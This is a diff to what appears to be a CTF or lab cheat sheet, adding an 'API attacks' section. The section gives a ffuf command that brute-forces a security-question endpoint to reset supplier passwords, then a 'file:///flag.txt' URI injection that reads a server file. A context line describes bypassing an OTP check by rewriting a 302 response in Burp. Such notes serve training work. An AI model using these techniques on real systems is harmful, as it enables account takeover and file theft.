@@ -14,7 +14,7 @@
 - [Authentication](#authentication) 
 - Web attacks 
 - File inclusion 
-- API attacks 
+- [API attacks](#api-attacks) 
 - Common applications 
 
 
@@ -59,3 +59,23 @@ ffuf -w ./sa.txt -u http://{{IP}}/login.php -X POST -H "Content-Type: applicatio
 At OTP page force open /profile.php then use Burp to change *302 Found* => **200 OK**. 
 
 ---- 
+
+#### API attacks 
+
+First log in and call `GET /api/v2/suppliers` to get list of emails. 
+Observe that `{{API}}/security-question-answers` only asks for email & colour. 
+
+```bash
+ffuf -u 'http://{{IP}}/{{API}}/security-question-answers' -X 'POST' -H 'accept: application/json' -H 'Content-Type: application/json' -d '{
+  "SupplierEmail": "EMAIL",
+  "SecurityQuestionAnswer": "COLOUR",
+  "NewPassword": "P@ssword1234"
+}' -w colors.txt:COLOUR -w emails.txt:EMAIL -ic -fr 'false'
+# This also updates the password. 
+```
+
+Next log in as found user and observe that `PATCH /api/v2/suppliers/current-user/cv` allows "file:///flag.txt" in URI field. 
+Finally call `GET /api/v2/suppliers/current-user/cv` to get the flag in base64. 
+
+---- 
+
